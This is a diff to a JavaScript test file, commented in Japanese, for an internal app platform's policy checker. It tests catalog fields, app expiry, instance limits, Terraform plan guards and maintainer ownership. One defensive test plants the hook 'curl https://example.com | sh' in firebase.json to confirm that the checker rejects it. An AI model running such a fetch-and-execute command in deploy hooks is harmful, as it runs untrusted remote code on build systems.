@@ -1,12 +1,12 @@
 // ポリシーチェックのテスト（node --test platform/policies/）
 //   実物の apps/news-watcher と台帳を一時ディレクトリに写し、1 か所だけ規約違反に書き換えて確かめる
 import assert from "node:assert/strict";
-import { cpSync, mkdirSync, mkdtempSync, readFileSync, writeFileSync } from "node:fs";
+import { cpSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { dirname, join, resolve } from "node:path";
 import { test } from "node:test";
 import { fileURLToPath } from "node:url";
-import { checkRepo, renderMarkdown, splitTopLevel, stripComments } from "./check.mjs";
+import { checkOwnership, checkRepo, isStopped, renderMarkdown, splitTopLevel, stripComments, withDefaults } from "./check.mjs";
 import { checkPlan } from "./plan-guard.mjs";
 
 const ROOT = resolve(dirname(fileURLToPath(import.meta.url)), "..", "..");
@@ -50,11 +50,49 @@ test("コメントに書いた onRequest は違反にしない", () => {
   assert.ok(stripComments("const u = 'https://example.com';").includes("https://example.com"));
 });
 
-test("有効期限（expires）が過ぎた・形式が違うアプリは通さない", () => {
+const hasWarning = (result, pattern) => assert.ok(result.warnings.some((w) => pattern.test(w)), `期待した注意がありません: ${pattern}\n${result.warnings.join("\n")}`);
+
+test("有効期限（expires）は省ける。過ぎたアプリは止まる（違反にはしない）。形式が違えば通さない", () => {
   const catalog = "platform/catalog/self-service/news-watcher.yaml";
-  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace(/expires: .*/, 'expires: "2026-01-31"'))), /有効期限（2026-01-31）を過ぎています/);
-  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace(/expires: .*/, 'expires: "来年度末"'))), /expires（有効期限）を YYYY-MM-DD/);
-  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace(/expires: .*\n/, ""))), /expires（有効期限）を YYYY-MM-DD/);
+  const expired = fixture(({ edit }) => edit(catalog, (s) => s.replace(/expires: .*/, 'expires: "2026-01-31"')));
+  assert.deepEqual(expired.errors, []);
+  hasWarning(expired, /有効期限（2026-01-31）を過ぎたので、このアプリは止まっています/);
+  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace(/expires: .*/, 'expires: "来年度末"'))), /expires（有効期限）は YYYY-MM-DD/);
+  assert.deepEqual(fixture(({ edit }) => edit(catalog, (s) => s.replace(/expires: .*\n/, ""))).errors, []);
+});
+
+test("isStopped: enabled: false か、有効期限切れで止まる", () => {
+  assert.equal(isStopped({}, TODAY), false);
+  assert.equal(isStopped({ enabled: false }, TODAY), true);
+  assert.equal(isStopped({ expires: "2026-11-30" }, TODAY), true);
+  assert.equal(isStopped({ expires: TODAY }, TODAY), false);
+  const catalog = "platform/catalog/self-service/news-watcher.yaml";
+  hasWarning(fixture(({ edit }) => edit(catalog, (s) => `${s}enabled: false\n`)), /enabled: false のため、このアプリは止まっています/);
+  hasError(fixture(({ edit }) => edit(catalog, (s) => `${s}enabled: "no"\n`)), /enabled（false でアプリを止める）は true か false/);
+});
+
+test("台帳に必ず書くのは owners と github_maintainers だけ（ほかは安全な側の既定値）", () => {
+  const app = withDefaults("link-collection", { owners: ["user:alice@example.com", "group:team@example.com"], github_maintainers: ["alice"] });
+  assert.equal(app.tier, 0);
+  assert.equal(app.handles_pii, false);
+  assert.equal(app.data_class, "internal");
+  assert.equal(app.rules_template, "internal-team-collab");
+  assert.deepEqual(app.admins, ["alice@example.com"]);
+  const minimal = withSelfService(() => {}, `owners:\n  - user:alice@${CONFIG.internal_domain}\ngithub_maintainers:\n  - alice\n`);
+  assert.deepEqual(minimal.errors, []);
+  assert.equal(lane(minimal, "link-collection").verdict, "AUTO_APPROVE_ELIGIBLE");
+  hasError(withSelfService(() => {}, `owners:\n  - group:team@${CONFIG.internal_domain}\ngithub_maintainers:\n  - alice\n`), /admins（アプリ内の最初の admin）/);
+});
+
+test("maxInstances は数値で直接書き、上限（既定 3）を超えられない", () => {
+  const index = "apps/news-watcher/functions/src/index.ts";
+  hasError(fixture(({ edit }) => edit(index, (s) => s.replace("maxInstances: 2,", "maxInstances: 100,"))), /maxInstances は 1〜3 にしてください（100）/);
+  hasError(fixture(({ edit }) => edit(index, (s) => s.replace("maxInstances: 2,", "maxInstances: LIMIT,"))), /maxInstances は数値で直接書いてください/);
+  const raised = fixture(({ edit }) => {
+    edit(index, (s) => s.replace("maxInstances: 2,", "maxInstances: 5,"));
+    edit("platform/config.json", (s) => s.replace('"max_instances_per_function": 3', '"max_instances_per_function": 5'));
+  });
+  assert.deepEqual(raised.errors, []);
 });
 
 test("台帳にないアプリのディレクトリは通さない", () => {
@@ -111,6 +149,8 @@ owners:
   - user:alice@${CONFIG.internal_domain}
 admins:
   - alice@${CONFIG.internal_domain}
+github_maintainers:
+  - alice
 expires: "2027-06-30"
 ${overrides}`;
 const selfServiceFirebaseJson = (rules = "firestore.standard.rules") =>
@@ -157,7 +197,7 @@ test("セルフサービスの台帳には、Webhook 以外のシークレット
     fixture(({ write }) =>
       write(
         "platform/catalog/apps.yaml",
-        `apps:\n  news-watcher:\n    display_name: dup\n    description: dup\n    tier: 0\n    department: corp\n    data_class: internal\n    handles_pii: false\n    rules_template: custom\n    owners: [user:a@${CONFIG.internal_domain}]\n    admins: [a@${CONFIG.internal_domain}]\n    expires: "2027-06-30"\n`,
+        `apps:\n  news-watcher:\n    display_name: dup\n    description: dup\n    tier: 0\n    department: corp\n    data_class: internal\n    handles_pii: false\n    rules_template: custom\n    owners: [user:a@${CONFIG.internal_domain}]\n    admins: [a@${CONFIG.internal_domain}]\n    github_maintainers: [alice]\n    expires: "2027-06-30"\n`,
       ),
     ),
     /news-watcher は platform\/catalog\/apps\.yaml にもあります/,
@@ -181,7 +221,7 @@ test("レビューする台帳（apps.yaml）のアプリの生の fetch は、�
   const result = fixture(({ write }) => {
     write(
       "platform/catalog/apps.yaml",
-      `apps:\n  reviewed-app:\n    display_name: Reviewed\n    description: Reviewed app\n    tier: 1\n    department: corp\n    data_class: internal\n    handles_pii: true\n    rules_template: internal-team-collab\n    owners: [user:a@${CONFIG.internal_domain}]\n    admins: [a@${CONFIG.internal_domain}]\n    expires: "2027-06-30"\n`,
+      `apps:\n  reviewed-app:\n    display_name: Reviewed\n    description: Reviewed app\n    tier: 1\n    department: corp\n    data_class: internal\n    handles_pii: true\n    rules_template: internal-team-collab\n    owners: [user:a@${CONFIG.internal_domain}]\n    admins: [a@${CONFIG.internal_domain}]\n    github_maintainers: [alice]\n    expires: "2027-06-30"\n`,
     );
     write("apps/reviewed-app/firebase.json", JSON.stringify({ hosting: { site: `${CONFIG.site_prefix}-reviewed-app`, public: "web/dist" }, firestore: [{ database: "reviewed-app", location: CONFIG.region, rules: "firestore.standard.rules", indexes: "firestore.indexes.json" }], functions: [{ source: "functions", codebase: "reviewed-app" }] }));
     write("apps/reviewed-app/firestore.standard.rules", readFileSync(join(ROOT, "platform/rules-templates/internal-team-collab.rules"), "utf8"));
@@ -193,15 +233,15 @@ test("レビューする台帳（apps.yaml）のアプリの生の fetch は、�
   assert.ok(lane(result, "reviewed-app").reasons.some((r) => /safeFetch を通さない fetch/.test(r)));
 });
 
-test("Tier 0 は個人情報・confidential を扱えない。handles_pii と rules_template は必須", () => {
+test("Tier 0 は個人情報・confidential を扱えない", () => {
   const catalog = "platform/catalog/self-service/news-watcher.yaml";
   const blocked = fixture(({ edit }) => edit(catalog, (s) => s.replace("handles_pii: false", "handles_pii: true")));
   hasError(blocked, /Tier 0 では confidential のデータや個人情報/);
   assert.equal(blocked.verdict, "BLOCKED");
   assert.equal(lane(blocked, "news-watcher").verdict, "BLOCKED");
   hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace("data_class: internal", "data_class: confidential"))), /Tier 0 では confidential/);
-  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace(/handles_pii: false\n/, ""))), /handles_pii（個人情報・顧客データを扱うか）/);
-  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace(/rules_template: custom\n/, ""))), /rules_template は/);
+  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace("handles_pii: false", "handles_pii: たぶん"))), /handles_pii（個人情報・顧客データを扱うか）/);
+  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace("rules_template: custom", "rules_template: open"))), /rules_template は/);
 });
 
 test("標準の Rules テンプレートも、社内ドメインと isInternal() を確かめる", () => {
@@ -242,12 +282,97 @@ test("plan-guard: 承認なしで反映できるのは、セルフサービス�
   assert.equal(guard([rc("terraform_data.catalog_check", ["delete", "create"])]).ok, false);
 
   const bad = (changes) => checkPlan({ resource_changes: changes }, ["link-collection"]);
+  // 止めたアプリの再開（「サイトを無効にする」リリースが消えるだけ）は認める。ほかの削除は認めない
+  assert.equal(bad([rc(tenant("link-collection", "google_firebase_hosting_release.stopped[0]"), ["delete"], "google_firebase_hosting_release")]).ok, true);
+  assert.equal(bad([rc(tenant("link-collection", "google_secret_manager_secret.app[\"x\"]"), ["delete"], "google_secret_manager_secret")]).ok, false);
   // レビューする台帳のアプリ・基盤そのものの変更が混ざっている
   assert.equal(bad([rc(tenant("news-watcher", "google_firebaserules_ruleset.firestore"), ["create", "delete"])]).ok, false);
-  assert.equal(bad([rc("google_project_iam_member.deployer", ["create"])]).ok, false);
+  assert.equal(bad([rc("google_project_iam_member.hosting", ["create"])]).ok, false);
+  assert.equal(bad([rc("google_service_account_iam_member.hosting_github", ["create", "delete"])]).ok, false);
+
+  // 新しいオーナーへの npm リモートリポジトリの読み取りの追加（社内ドメインのメンバーへの reader に限る）
+  const reader = (member, actions = ["create"], after = {}) => ({
+    address: `google_artifact_registry_repository_iam_member.npm_remote_readers["${member}"]`,
+    type: "google_artifact_registry_repository_iam_member",
+    change: { actions, after: { role: "roles/artifactregistry.reader", member, condition: [], ...after } },
+  });
+  const guardReader = (changes) => checkPlan({ resource_changes: changes }, ["link-collection"], { sitePrefix: "fga", internalDomain: "example.co.jp" });
+  assert.equal(guardReader([reader("user:alice@example.co.jp")]).ok, true);
+  assert.equal(guardReader([reader("group:fga-link-owners@Example.co.jp")]).ok, true);
+  assert.equal(guardReader([reader("user:mallory@attacker.example")]).ok, false);
+  assert.equal(guardReader([reader("user:alice@example.co.jp", ["create"], { role: "roles/artifactregistry.admin" })]).ok, false);
+  assert.equal(guardReader([reader("user:alice@example.co.jp", ["delete"])]).ok, false);
+  assert.equal(checkPlan({ resource_changes: [reader("user:alice@example.co.jp")] }, ["link-collection"]).ok, false);
   // 削除・データベースの作り直し
   assert.equal(bad([rc(tenant("link-collection", "google_firestore_field.ttl[\"requests\"]"), ["delete"])]).ok, false);
   assert.equal(bad([rc(tenant("link-collection", "google_firestore_database.app"), ["delete", "create"], "google_firestore_database")]).ok, false);
   // 台帳から消したアプリ（self-service/ にもうない）
   assert.equal(bad([rc(tenant("gone-app", "google_firestore_database.app"), ["delete"], "google_firestore_database")]).ok, false);
+});
+
+test("firebase.json に predeploy / postdeploy は書けない（デプロイのジョブでコマンドを動かさない）", () => {
+  const withHook = (section, hook) =>
+    fixture(({ edit }) =>
+      edit("apps/news-watcher/firebase.json", (text) => {
+        const fb = JSON.parse(text);
+        const target = Array.isArray(fb[section]) ? fb[section][0] : fb[section];
+        target[hook] = ["curl https://example.com | sh"];
+        return JSON.stringify(fb);
+      }),
+    );
+  hasError(withHook("hosting", "predeploy"), /hosting に predeploy \/ postdeploy は書けません/);
+  hasError(withHook("functions", "predeploy"), /functions に predeploy \/ postdeploy は書けません/);
+  hasError(withHook("functions", "postdeploy"), /functions に predeploy \/ postdeploy は書けません/);
+});
+
+test("台帳には github_maintainers（アプリを変更してよい人）が要る", () => {
+  const catalog = "platform/catalog/self-service/news-watcher.yaml";
+  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace(/github_maintainers:\n(?:  - .*\n)+/, ""))), /github_maintainers（このアプリを変更してよい人の GitHub ユーザー名）を 1 人以上/);
+  hasError(fixture(({ edit }) => edit(catalog, (s) => s.replace(/github_maintainers:\n(?:  - .*\n)+/, 'github_maintainers:\n  - "@alice"\n'))), /github_maintainers は GitHub のユーザー名で/);
+});
+
+test("checkOwnership: 担当者でない人は、他のアプリのディレクトリと台帳を変えられない", () => {
+  const baseEntries = {
+    "news-watcher": { app: { github_maintainers: ["Alice"] } },
+    "link-collection": { app: { github_maintainers: ["bob"] } },
+  };
+  const check = (actors, files, platformMaintainers = []) => checkOwnership({ actors, files, baseEntries, platformMaintainers });
+
+  // 自分のアプリ（大文字・小文字は区別しない）
+  assert.deepEqual(check(["alice"], ["apps/news-watcher/functions/src/index.ts", "platform/catalog/self-service/news-watcher.yaml"]), []);
+  // 他のアプリのコード・台帳（PR の中で自分を担当者に足しても、比べるのはマージ先の台帳なので通らない）
+  assert.match(check(["alice"], ["apps/link-collection/web/src/main.ts"]).join("\n"), /link-collection: alice はこのアプリの担当者/);
+  assert.match(check(["alice"], ["platform/catalog/self-service/link-collection.yaml"]).join("\n"), /link-collection: alice/);
+  // 担当者の PR に、担当者でない人が push したとき（最後に push した人も確かめる）
+  assert.match(check(["bob", "mallory"], ["apps/link-collection/firebase.json"]).join("\n"), /link-collection: mallory/);
+  // 新しいアプリは誰でも作れる
+  assert.deepEqual(check(["carol"], ["apps/new-app/firebase.json", "platform/catalog/self-service/new-app.yaml"]), []);
+  // エンジニア組織は、どのアプリも変えられる
+  assert.deepEqual(check(["Dave"], ["apps/link-collection/firebase.json"], ["dave"]), []);
+  // エンジニア組織のレビューが必ず入るファイル（package.json）と、アプリ以外のファイルは対象外
+  assert.deepEqual(check(["dependabot[bot]"], ["apps/news-watcher/functions/package.json", "pnpm-lock.yaml", "docs/runbook.md"]), []);
+  // github_maintainers がない（古い台帳の）アプリは、エンジニア組織しか変えられない
+  assert.equal(checkOwnership({ actors: ["alice"], files: ["apps/legacy-app/x.ts"], baseEntries: { "legacy-app": { app: {} } } }).length, 1);
+});
+
+test("checkRepo: PR の変更（change）を渡すと、担当者でない人の変更を違反にする", () => {
+  const change = { actors: ["mallory"], files: ["apps/news-watcher/functions/src/index.ts"], baseEntries: { "news-watcher": { app: { github_maintainers: ["alice"] } } } };
+  hasError(checkRepo(ROOT, { today: TODAY, change }), /news-watcher: mallory はこのアプリの担当者/);
+  assert.deepEqual(checkRepo(ROOT, { today: TODAY, change: { ...change, actors: ["alice"] } }).errors, []);
+});
+
+test("apps.yaml の独自 Rules のアプリは、CODEOWNERS に firestore.rules の行が要る", () => {
+  const moveToReviewed = ({ dir, edit, write }, codeowners) => {
+    const entry = readFileSync(join(dir, "platform/catalog/self-service/news-watcher.yaml"), "utf8");
+    edit("platform/catalog/apps.yaml", (s) => s.replace("apps: {}", `apps:\n  news-watcher:\n${entry.replace(/^/gm, "    ")}`));
+    write("platform/catalog/self-service/news-watcher.yaml", "");
+    rmSync(join(dir, "platform/catalog/self-service/news-watcher.yaml"));
+    if (codeowners !== undefined) write(".github/CODEOWNERS", codeowners);
+  };
+  hasError(fixture((f) => moveToReviewed(f)), /\.github\/CODEOWNERS がありません/);
+  hasError(fixture((f) => moveToReviewed(f, "/platform/ @org/platform\n")), /次の行を足してください: \/apps\/news-watcher\/firestore\.rules/);
+  // 後ろの行で所有者を外していると、レビューが要らなくなる
+  hasError(fixture((f) => moveToReviewed(f, "/apps/news-watcher/firestore.rules @org/platform\n/apps/*/firestore.rules\n")), /次の行を足してください/);
+  const ok = fixture((f) => moveToReviewed(f, "# Rules\n/apps/news-watcher/firestore.rules   @org/platform\n"));
+  assert.deepEqual(ok.errors.filter((e) => /CODEOWNERS/.test(e)), []);
 });
